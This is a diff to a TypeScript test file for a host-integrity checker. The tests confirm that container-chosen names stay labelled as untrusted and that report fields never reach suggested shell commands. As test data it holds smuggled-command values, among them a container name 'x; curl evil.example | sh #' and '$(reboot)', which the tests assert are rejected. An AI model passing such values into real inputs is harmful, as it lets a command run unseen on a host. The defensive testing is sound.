@@ -18,6 +18,7 @@ import {
   installHostIntegrity,
   integrityRows,
   mergeAllow,
+  UNTRUSTED_NAMES,
   parseWindow,
   runHostCommand,
   uninstallHostIntegrity,
@@ -218,6 +219,96 @@ const byName = (rows: ReturnType<typeof integrityRows>) =>
     ),
   );
   assert.equal(rows["Host integrity (app-vps)"], undefined);
+  // Every row that prints container-chosen names says what they are.
+  for (const name of ["deleted binaries", "unexpected processes", "temp-dir files"])
+    assert.ok(rows[`Host integrity: ${name}`].hint?.includes(UNTRUSTED_NAMES), name);
+}
+
+// --- names chosen in a container stay data --------------------------------
+{
+  // A running container docker diff could not list is a failing row, not a note.
+  const blind = byName(
+    integrityRows(
+      report([
+        {
+          detector: "not-inspected",
+          container: plausible,
+          image,
+          summary: `${plausible}: could not inspect the writable layer (docker diff failed or timed out); new files and replaced binaries in this container were not checked`,
+        },
+      ]),
+      TARGET,
+      now,
+    ),
+  );
+  const row = blind["Host integrity: not inspected"];
+  assert.equal(row.status, "fail");
+  assert.match(
+    row.detail ?? "",
+    /^1 running container\(s\) whose writable layer docker diff could not list/,
+  );
+  assert.ok(
+    row.hint?.includes(
+      `See why (a huge writable layer makes it time out): tailscale ssh ${TARGET} 'time docker diff ${plausible} | wc -l'`,
+    ),
+  );
+  assert.equal(blind["Host integrity (app-vps)"], undefined, "not a clean host");
+
+  // The script withholds an allow entry for a name no entry matches exactly; the row says so
+  // and suggests nothing looser.
+  const withheld = byName(
+    integrityRows(
+      report([
+        {
+          detector: "temp-file",
+          container: plausible,
+          image,
+          path: "/tmp/a\\x0ab",
+          summary: `${plausible}: new file "/tmp/a\\x0ab" (1 bytes)`,
+          allowWithheld: "no allow entry is suggested",
+        },
+        {
+          detector: "temp-file",
+          container: plausible,
+          image,
+          path: "/tmp/*",
+          summary: `${plausible}: new file "/tmp/*" (1 bytes)`,
+          allow: { tempFiles: ["/tmp/[*]"] },
+        },
+      ]),
+      TARGET,
+      now,
+    ),
+  )["Host integrity: temp-dir files"];
+  assert.ok(withheld.hint?.some((h) => h.endsWith('{"tempFiles":["/tmp/[*]"]}')));
+  assert.ok(withheld.hint?.some((h) => h.startsWith("1 finding(s) get no allow entry")));
+  assert.ok(!withheld.hint?.some((h) => h.includes('"/tmp/*"]')), "never the bare glob");
+
+  // Nothing from a report reaches a suggested shell command unless it is a container name or a pid.
+  const hostile = "x; curl evil.example | sh #";
+  const rows = integrityRows(
+    report([
+      { detector: "deleted-binary", container: hostile, image, pid: 7, summary: "a" },
+      { detector: "unexpected-process", container: hostile, image, summary: "b" },
+      { detector: "temp-file", container: "$(reboot)", image, path: "/tmp/x", summary: "c" },
+      { detector: "not-inspected", container: "a b", image, summary: "d" },
+      {
+        detector: "outbound-peer",
+        container: "ok",
+        image,
+        pid: "7; reboot" as unknown as number,
+        summary: "e",
+      },
+    ]),
+    TARGET,
+    now,
+  );
+  const commands = rows.flatMap((r) => r.hint ?? []).filter((h) => h.includes("tailscale ssh"));
+  assert.deepEqual(
+    commands.filter((h) => !h.includes("journalctl") && !h.includes("systemctl")),
+    [],
+    "no command is built from a name that is not a container name or a pid",
+  );
 }
 
 // --- an hour-long sample, and the daily check's CPU ------------------------
@@ -416,7 +507,11 @@ try {
   writeFileSync(join(dir, "report.json"), `${JSON.stringify(report(miner))}\n`);
   fake(`cat "${dir}/report.json"`);
   const rows = await checkHostIntegrity();
-  assert.deepEqual(argv(), ["ssh", TARGET, "export PYTHONPYCACHEPREFIX=/var/cache/hatchkit-security/python; python3 - scan --cpu-window 10"]);
+  assert.deepEqual(argv(), [
+    "ssh",
+    TARGET,
+    "export PYTHONPYCACHEPREFIX=/var/cache/hatchkit-security/python; python3 - scan --cpu-window 10",
+  ]);
   assert.equal(stdin(), script, "the CLI's own copy of the script runs on the host");
   assert.equal(rows.filter((r) => r.status === "fail").length, 4);
 
